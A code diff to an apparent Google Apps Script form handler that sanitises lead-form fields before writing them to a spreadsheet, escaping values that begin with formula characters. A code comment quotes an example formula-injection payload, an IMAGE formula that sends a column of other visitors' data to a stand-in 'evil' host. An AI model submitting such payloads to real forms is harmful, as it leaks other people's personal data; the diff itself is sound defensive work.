@@ -46,18 +46,18 @@ function doPost(e) {
     }
     sheet.appendRow([
       new Date(),
-      data.name || '',
-      data.email || '',
-      data.phone || '',
-      data.role || '',
-      data.company || '',
-      data.website || '',
-      data.type || '',
-      data.services || '',
-      data.timeline || '',
-      data.budget || '',
-      data.referral || '',
-      data.problem || '',
+      cell(data.name),
+      cell(data.email),
+      cell(data.phone),
+      cell(data.role),
+      cell(data.company),
+      cell(data.website),
+      cell(data.type),
+      cell(data.services),
+      cell(data.timeline),
+      cell(data.budget),
+      cell(data.referral),
+      cell(data.problem),
     ])
     // The row is the record; a failed alert email must not fail the submission.
     var mailed = false
@@ -94,6 +94,14 @@ function sendAlert(data) {
     body: text,
   })
   return true
+}
+
+// Sheets runs any value starting with = + - @ as a formula, so a visitor could
+// submit e.g. =IMAGE("https://evil/?"&C:C) to leak other leads when the sheet is
+// opened. A leading apostrophe forces it to be stored as plain text.
+function cell(v) {
+  var s = String(v || '')
+  return /^[=+\-@\t\r]/.test(s) ? "'" + s : s
 }
 
 function esc(s) {
